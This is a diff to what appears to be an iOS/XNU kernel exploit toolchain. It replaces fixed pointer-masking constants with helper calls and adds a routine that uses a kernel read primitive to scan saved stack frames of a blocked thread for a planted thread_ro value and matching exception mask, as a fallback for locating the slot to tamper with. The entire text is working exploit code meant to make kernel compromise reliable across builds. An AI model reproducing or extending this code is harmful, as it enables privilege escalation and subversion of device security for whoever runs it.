@@ -47,9 +47,6 @@ enum { kDuoWorkerMaxWrite = 0x200 };
 
 static const uint64_t kDuoWorkerTROStackSlot = UINT64_C(0x128);
 static const uint64_t kDuoWorkerTROMaskSlot = UINT64_C(0x138);
-static const uint64_t kDuoWorkerVAMask = UINT64_C(0x3ffffffffff);
-static const uint64_t kDuoWorkerVASign = UINT64_C(0x20000000000);
-static const uint64_t kDuoWorkerTagMask = UINT64_C(0x0f00000000000000);
 
 _Static_assert(sizeof(RCDuoTROPostWakePlan) == 64,
                "TRO post-wake plan wire layout changed");
@@ -678,18 +675,58 @@ void RCDuoWorkerIOClose(RCDuoWorkerIO *io) {
 }
 
 static BOOL RCIOIsKernelPointer(uint64_t value) {
-    uint64_t normalized = value | kDuoWorkerTagMask;
-    return value != 0 &&
-        (normalized & UINT64_C(0xfffffc0000000000)) ==
-            UINT64_C(0xfffffc0000000000) &&
-        (value & kDuoWorkerVASign) != 0;
+    return RCDuoWorkerIsKernelPointer(value);
 }
 
 static uint64_t RCIOPointerForAccess(uint64_t raw) {
-    if (RCIOIsKernelPointer(raw)) return raw;
-    uint64_t value = raw & kDuoWorkerVAMask;
-    if (value & kDuoWorkerVASign) value |= ~kDuoWorkerVAMask;
-    return (value & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask);
+    return RCDuoWorkerCanonicalizePointer(raw);
+}
+
+static BOOL RCIOKQuietRead64(uint64_t address, uint64_t *value) {
+    return krw_kreadbuf(address, value, sizeof(*value)) == KRWStatusOK;
+}
+
+/*
+ * Build-agnostic recovery for the spilled thread_ro slot (lara-f2
+ * rc_term_find_spilled_tro + Cyanide mask validation): walk the saved frame
+ * chain from the blocked helper's kernel stack and accept the qword equal to
+ * dummyTro only when the adjacent exception-mask qword matches.
+ */
+static BOOL RCIOWorkerFindTROSlot(uint64_t kstack, uint64_t kernelSP,
+                                  uint64_t dummyTro, uint64_t masks,
+                                  uint64_t *slotOut, uint64_t *maskOut) {
+    uint64_t fpRaw = 0;
+    if (!kstack || !kernelSP || !slotOut) return NO;
+    if (!RCIOKQuietRead64(kstack + 0x50, &fpRaw)) return NO;
+    uint64_t fp = RCIOPointerForAccess(fpRaw);
+    for (unsigned frame = 0; frame < 24; ++frame) {
+        if (!RCIOIsKernelPointer(fp) || fp <= kernelSP || fp >= kstack)
+            break;
+        uint64_t prevRaw = 0;
+        if (!RCIOKQuietRead64(fp, &prevRaw)) break;
+        uint64_t lo = kernelSP;
+        if (fp - lo > 0x400) lo = fp - 0x400;
+        for (uint64_t slot = lo & ~7ULL; slot + 0x20 <= fp; slot += 8) {
+            uint64_t value = 0;
+            if (!RCIOKQuietRead64(slot, &value)) continue;
+            if (value != dummyTro) continue;
+            uint64_t masksA = 0, masksB = 0;
+            BOOL okA = RCIOKQuietRead64(slot + 0x10, &masksA);
+            BOOL okB = RCIOKQuietRead64(slot + 0x18, &masksB);
+            if (okA && masksA == masks) {
+                *slotOut = slot;
+                if (maskOut) *maskOut = masksA;
+                return YES;
+            }
+            if (okB && masksB == masks) {
+                *slotOut = slot;
+                if (maskOut) *maskOut = masksB;
+                return YES;
+            }
+        }
+        fp = RCIOPointerForAccess(prevRaw);
+    }
+    return NO;
 }
 
 static BOOL RCIOWorkerRead64(uint64_t address, uint64_t *value,
@@ -894,16 +931,26 @@ static BOOL RCIOWorkerTROScript(
     result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
     maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
     result.phase = 3;
-    if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
-                          "saved-tro") ||
-        !RCIOWorkerRead64(maskSlot, &result.savedMask,
-                          "saved-mask") ||
-        result.savedTro != plan.dummyTro ||
+    BOOL fixedRead =
+        RCIOWorkerRead64(result.troSlot, &result.savedTro, "saved-tro") &&
+        RCIOWorkerRead64(maskSlot, &result.savedMask, "saved-mask");
+    if (!fixedRead || result.savedTro != plan.dummyTro ||
         result.savedMask != plan.masks) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
-            result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
-        goto release_mutex;
+        uint64_t scanSlot = 0, scanMask = 0;
+        if (RCIOWorkerFindTROSlot(kstack, result.kernelSP, plan.dummyTro,
+                                  plan.masks, &scanSlot, &scanMask)) {
+            result.troSlot = scanSlot;
+            result.savedTro = plan.dummyTro;
+            result.savedMask = scanMask;
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_signature=SCAN sp=0x%016llx slot=0x%016llx mask=0x%016llx\n",
+                result.kernelSP, result.troSlot, result.savedMask);
+        } else {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
+                result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
+            goto release_mutex;
+        }
     }
     fprintf(stderr,
         "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx\n",
